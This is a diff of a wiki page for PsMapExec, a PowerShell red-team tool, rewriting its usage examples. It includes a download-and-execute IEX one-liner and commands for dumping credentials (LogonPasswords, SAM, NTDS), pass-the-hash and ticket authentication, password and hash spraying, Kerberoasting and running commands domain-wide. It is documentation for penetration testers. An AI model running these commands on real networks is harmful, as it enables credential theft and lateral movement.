@@ -12,43 +12,26 @@ Welcome to the PsMapExec Wiki. The purpose of the Wiki is to give insturction on
 ```powershell
 IEX(New-Object System.Net.WebClient).DownloadString("https://raw.githubusercontent.com/The-Viper-One/PsMapExec/main/PsMapExec.ps1")
 ```
-### Quick examples
-```bash
-# Execute WMI commands over all systems in the domain using password authentication
- PsMapExec -Targets all -Method WMI -Username Admin -Password Pass -Command whoami
+### Example
+```powershell
 
-# Execute WinRM commands over all systems in the domain using hash authentication
-PsMapExec -Targets all -Method WinRM -Username Admin -Hash [Hash] -Command whoami
+# Do stuff over SMB
+PsMapExec SMB -Targets "ALL" -Username "user" -Password "Pass" -Command "ipconfig"
+PsMapExec SMB -Targets "Workstations" -Username "user" -Password "Pass" -Module "LogonPasswords" -ShowOutput
+PsMapExec SMB -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Module "KerbDump" -ShowOutput
+PsMapExec SMB -Targets "10.10.10.0/24" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..."
 
-# Check RDP Access against workstations in the domain and using local authentication
-PsMapExec -Targets Workstations -Method RDP -Username LocalAdmin -Password Pass -LocalAuth
- 
-# Dump SAM on a single system using SMB and a -ticket for authentication
-PsMapExec -Targets DC01.Security.local -Method SMB -Ticket [Base64-Ticket] -Module SAM
+# Do stuff over WMI
+PsMapExec WMI -Targets "Servers" -Username "user" -Password "Pass" -Command "ipconfig"
+PsMapExec WMI -Targets "Servers" -Username "administrator" -Password "Pass" -Module "SCCM" -LocalAuth
+PsMapExec WMI -Targets "WKSTN0*" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..."
 
-# Check SMB Signing on all domain systems
-PsMapExec -Targets All -Method GenRelayList
+# Do stuff over WinRM
+PsMapExec WinRM -Targets "ALL" -Username "user" -Password "Pass" -Command "ipconfig"
+PsMapExec WinRM -Targets "C:\scope.txt" -Ticket "doIFmjCCBZagAwIBBaEDAgEWooIE..."
+PsMapExec WinRM -Targets "DC01.Security.local" -Username "user" -Hash "8846F7EAEE8FB117AD06BDD830B7586C" -Module "NTDS" -ShowOutput
 
-# Dump LogonPasswords on all Domain Controllers over WinRM
-PsMapExec -Targets DCs -Method WinRM -Username Admin -Password Pass -Module LogonPasswords
-
-# Use WMI to check current user admin access from systems read from a text file
-PsMapExec -Targets C:\temp\Systems.txt -Method WMI
-
-# Spray passwords across all accounts in the domain
-PsMapExec -Method Spray -SprayPassword [Password]
-
-# Spray Hashes across all accounts in the domain that have AdminCount=1
-PsMapExec -Targets "AdminCount=1" -Method Spray -SprayHash [Hash]
-
-# Spray Hashes across all Domain Admin group users
-PsMapExec -Targets "Domain Admins" -Method Spray -SprayHash [Hash]
-
-# Kerberoast 
-PsMapExec -Method Kerberoast -ShowOutput
-
-# IPMI
-PsMapExec -Targets 192.168.1.0/24 -Method IPMI
+# Do stuff over LDAP
 ```
 
 ### Targets Acquisition
@@ -93,7 +76,7 @@ When  -Command and -Module are omitted, PsMapExec will simply check the provided
 PsMapExec [Method] -Targets All
 
 # With Password
-PsMapExec -Targets All -Username [Username] -Password [Password]
+PsMapExec [Method] -Targets All -Username [Username] -Password [Password]
 
 # With Hash
 PsMapExec [Method] -Targets All -Username [Username] -Hash [RC4/AES256/NTLM]
